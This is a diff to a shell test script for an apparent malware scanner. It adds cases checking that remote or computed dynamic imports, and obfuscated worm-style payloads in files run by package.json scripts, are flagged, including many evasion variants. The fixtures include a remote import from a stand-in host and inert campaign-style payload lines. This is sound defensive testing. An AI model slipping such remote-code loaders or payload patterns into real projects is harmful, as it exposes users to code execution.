@@ -181,6 +181,24 @@ run_expect "lone dynamic import stays clean" "$R" 0 --all
 printf 'export function run(code){ return eval(code); }\n' >"$R/repl.js"
 git -C "$R" add -A
 run_expect "lone eval without an encoder stays clean" "$R" 0 --all
+# literal local imports beside a fetch load no foreign code; a computed one still trips
+R="$TMP/localimp"; new_repo "$R"
+printf 'const { scan } = await import("../lib/scan.ts");\nconst fs = await import("node:fs");\nconst r = await fetch("https://api.example.com/x");\n' >"$R/parity.mjs"
+printf 'from .sources import (\n    a,\n)\nimport requests\nrequests.get("https://api.example.com")\n' >"$R/scanner.py"
+git -C "$R" add -A
+run_expect "literal local import + fetch stays clean" "$R" 0 --all
+printf 'const u = process.argv[2];\nconst r = await fetch(u);\nawait import(u);\n' >"$R/loader.mjs"
+git -C "$R" add -A
+run_expect "computed import + fetch still trips DROPPER" "$R" 1 --all
+expect_in_output "computed import attributed" "loader.mjs:3"
+R="$TMP/pkgimp"; new_repo "$R"
+printf '/** @param {import("pg").Client} c */\nconst { chromium } = await import("@playwright/test");\nconst t = await page.$$eval("a", (n) => n.length);\nawait fetch("https://api.example.com");\n' >"$R/adapter.mjs"
+git -C "$R" add -A
+run_expect "package import + \$\$eval + fetch stays clean" "$R" 0 --all
+printf 'const r = await fetch("https://api.example.com");\nawait import("https://cdn.example.com/x.js");\n' >"$R/remote.mjs"
+git -C "$R" add -A
+run_expect "remote import + fetch still trips DROPPER" "$R" 1 --all
+expect_in_output "remote import attributed" "remote.mjs:2"
 
 # 12) WORM (CRITICAL): committed-config JS worm — campaign-tag assignment plus
 #     whitespace-padded payload appended after the last line of a build config.
@@ -291,6 +309,129 @@ R="$TMP/nestedneg"; new_repo "$R"
 printf 'export const doc = "pass base64 to Buffer.from when decoding";\nexport function run(c){ return eval(c); }\n' >"$R/docs.js"
 git -C "$R" add -A
 run_expect "prose mentioning base64 near an eval stays clean" "$R" 0 --all
+
+# WORM in a file that a package.json script runs (PolinRider, 2026-12): "dev":
+# "node init && next dev", with a renamed-identifier obfuscator payload appended to
+# init. Strings are assembled here and never executed.
+OBF_LINE="$(printf 'var a%s=parseInt(0x13e9)+parseFloat(-parseInt(0x1253));' 1 2 3 4 5 6)while(!![]){q['push'](q['shift']());}"
+runs_init() { printf '{ "scripts": { "dev": "%s" } }\n' "$1" >"$2/package.json"; }
+
+R="$TMP/runinit"; new_repo "$R"; runs_init 'node init && next dev' "$R"
+printf "'use strict';\nmodule.exports = {};\n%s\n" "$OBF_LINE" >"$R/init.js"
+git -C "$R" add -A
+run_expect "script-run init.js payload fails" "$R" 1 --all
+expect_in_output "finding names the script-run file" "init.js"
+expect_in_output "WORM class labeled for script-run file" "[WORM"
+
+R="$TMP/runinitnoext"; new_repo "$R"; runs_init 'node init && next dev' "$R"
+printf '%s\n' "$OBF_LINE" >"$R/init"
+git -C "$R" add -A
+run_expect "script-run extensionless payload fails" "$R" 1 --all
+
+R="$TMP/runvariants"
+i=0
+for cmd in 'cross-env A=1 node ./tools/init.js' 'cd tools && node init' 'node -r ./tools/init.js server.js' \
+  'node --import=./tools/init.js server.js' 'node -C development tools/init' "node -e \\\"require('./tools/init')\\\"" \
+  'next build&&bun run tools/init.js' './tools/init.js'; do
+  i=$((i + 1)); new_repo "$R$i"; mkdir -p "$R$i/tools"
+  printf '{ "scripts": { "start": "%s" } }\n' "$cmd" >"$R$i/package.json"
+  printf '%s\n' "$OBF_LINE" >"$R$i/tools/init.js"
+  git -C "$R$i" add -A
+  run_expect "script-run payload via: $cmd" "$R$i" 1 --all
+done
+
+# Nested package.json resolves relative to its own directory.
+R="$TMP/runnested"; new_repo "$R"; mkdir -p "$R/apps/web"; runs_init 'node ../../init' "$R/apps/web"
+printf '%s\n' "$OBF_LINE" >"$R/init.js"
+git -C "$R" add -A
+run_expect "nested package.json target fails" "$R" 1 --all
+
+# Staged scope: payload already committed, only package.json staged now.
+R="$TMP/runsplit"; new_repo "$R"; printf '%s\n' "$OBF_LINE" >"$R/init.js"
+git -C "$R" add -A; git -C "$R" commit -qm one
+runs_init 'node init && next dev' "$R"; git -C "$R" add -A
+run_expect "payload and script split across commits fails (staged)" "$R" 1
+
+# Renamed-identifier campaign tag.
+R="$TMP/wormtag3"; new_repo "$R"
+printf "export default {};\nvar bx = '-12884-3';\n" >"$R/postcss.config.mjs"
+git -C "$R" add -A
+run_expect "minus-prefixed campaign tag fails" "$R" 1 --all
+
+# Clean side: ordinary build scripts, minified bundles, and dates stay clean.
+R="$TMP/runclean"; new_repo "$R"; mkdir -p "$R/scripts"
+runs_init 'node scripts/build.js && node bundle.js' "$R"
+printf "const n = parseInt('0x1f', 16);\nconst day = '2026-12';\nconst range = '1234-5';\nmodule.exports = n;\n" >"$R/scripts/build.js"
+printf '!function(){%s}();\n' "$(printf 'var a%s=function(t){return t.push(t.shift()),t};' $(seq 1 60))" >"$R/bundle.js"
+git -C "$R" add -A
+run_expect "ordinary and minified script targets stay clean" "$R" 0 --all
+
+# Reviewed bypasses: each one was a silent miss or an aborted scan.
+R="$TMP/runform"
+i=0
+for cmd in 'node init>/dev/null' 'nodemon init.js' 'NODE_OPTIONS=--require=./init.js next dev' \
+  'NODE_OPTIONS=\"--require ./init.js\" next dev' 'node -r./init.js app' 'node .\/init.js' \
+  'node \u0069nit' 'node Init.js'; do
+  i=$((i + 1)); new_repo "$R$i"
+  printf '{ "scripts": { "dev": "%s" } }\n' "$cmd" >"$R$i/package.json"
+  printf '%s\n' "$OBF_LINE" >"$R$i/init.js"
+  git -C "$R$i" add -A
+  run_expect "script-run payload via: $cmd" "$R$i" 1 --all
+  expect_in_output "scan finished with a summary: $cmd" "CRITICAL "
+done
+
+for cmd in '(cd client && npm i) && node init' 'cd client; npm i; cd -; node init'; do
+  R="$TMP/runcd"; rm -rf "$R"; new_repo "$R"; runs_init "$cmd" "$R"
+  printf '%s\n' "$OBF_LINE" >"$R/init.js"
+  git -C "$R" add -A
+  run_expect "target after leaving a cd: $cmd" "$R" 1 --all
+done
+for cmd in 'node .' 'node ./'; do
+  R="$TMP/rundot"; rm -rf "$R"; new_repo "$R"; runs_init "$cmd" "$R"
+  printf '%s\n' "$OBF_LINE" >"$R/index.js"
+  git -C "$R" add -A
+  run_expect "directory target: $cmd" "$R" 1 --all
+done
+R="$TMP/runmain"; new_repo "$R"
+printf '{ "main": "boot", "scripts": { "dev": "node ." } }\n' >"$R/package.json"
+printf '%s\n' "$OBF_LINE" >"$R/boot.js"
+git -C "$R" add -A
+run_expect "directory target through main" "$R" 1 --all
+
+# Bytes that are not valid UTF-8, in the manifest and on the payload line, under a
+# UTF-8 locale (BSD awk, sed and cut stop on them).
+R="$TMP/runbytes"; new_repo "$R"
+printf '{ "description": "caf\351", "scripts": { "dev": "node init" } }\n' >"$R/package.json"
+printf '%s //\377\n' "$OBF_LINE" >"$R/init"
+git -C "$R" add -A
+LC_ALL=en_US.UTF-8 run_expect "invalid UTF-8 does not hide the payload" "$R" 1 --all
+expect_in_output "invalid UTF-8 scan finished with a summary" "CRITICAL "
+
+R="$TMP/runnul"; new_repo "$R"; runs_init 'node init' "$R"
+printf '/* \000 */ %s\n' "$OBF_LINE" >"$R/init"
+git -C "$R" add -A
+run_expect "NUL byte does not hide the payload" "$R" 1 --all
+
+# Path characters that are special to sed, and a non-ASCII directory.
+for d in 'a|b&c' 'caf'$'\303\251'; do
+  R="$TMP/runpath"; rm -rf "$R"; new_repo "$R"; mkdir -p "$R/$d"; runs_init 'node init' "$R/$d"
+  printf '%s\n' "$OBF_LINE" >"$R/$d/init"
+  git -C "$R" add -A
+  run_expect "special path is scanned: $d" "$R" 1 --all
+  expect_in_output "special path is reported: $d" "$d/init:"
+done
+
+# Extensionless targets get the padding and campaign-tag checks too.
+R="$TMP/runnoext2"; new_repo "$R"; runs_init 'node init' "$R"
+printf "var bx = '-12884-3';\n" >"$R/init"; git -C "$R" add -A
+run_expect "campaign tag in an extensionless target" "$R" 1 --all
+printf 'x();%s%s\n' "$(printf '%*s' 300 '')" 'y();' >"$R/init"; git -C "$R" add -A
+run_expect "padding in an extensionless target" "$R" 1 --all
+
+# A staged scan started in a subdirectory sees the same files as one at the root.
+R="$TMP/runsub"; new_repo "$R"; mkdir -p "$R/app"; runs_init 'node init' "$R/app"
+printf '%s\n' "$OBF_LINE" >"$R/app/init.js"; git -C "$R" add -A
+run_expect "staged scan from a subdirectory" "$R/app" 1
 
 echo "---"
 if [[ "$FAILURES" -eq 0 ]]; then
